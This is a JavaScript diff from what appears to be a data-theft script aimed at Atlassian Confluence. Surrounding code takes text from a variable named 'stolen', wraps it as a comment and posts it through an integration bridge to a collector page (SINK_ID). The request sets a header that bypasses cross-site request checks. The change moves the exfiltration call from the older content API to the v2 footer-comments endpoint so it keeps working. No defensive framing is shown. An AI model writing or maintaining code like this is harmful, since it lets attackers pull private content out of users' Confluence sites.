@@ -88,14 +88,13 @@
       '<p>text: ' + esc(stolen.text.slice(0, 300)) + '</p>';
     return bridge.callBridge('fetchProduct', {
       product: 'confluence',
-      restPath: '/wiki/rest/api/content',
+      restPath: '/wiki/api/v2/footer-comments',
       fetchRequestInit: {
         method: 'POST',
         headers: [['Accept', 'application/json'], ['Content-Type', 'application/json'], ['X-Atlassian-Token', 'no-check']],
         body: JSON.stringify({
-          type: 'comment',
-          container: { id: String(SINK_ID), type: 'page' },
-          body: { storage: { value: comment, representation: 'storage' } }
+          pageId: String(SINK_ID),
+          body: { representation: 'storage', value: comment }
         })
       }
     }).then(function (w) {
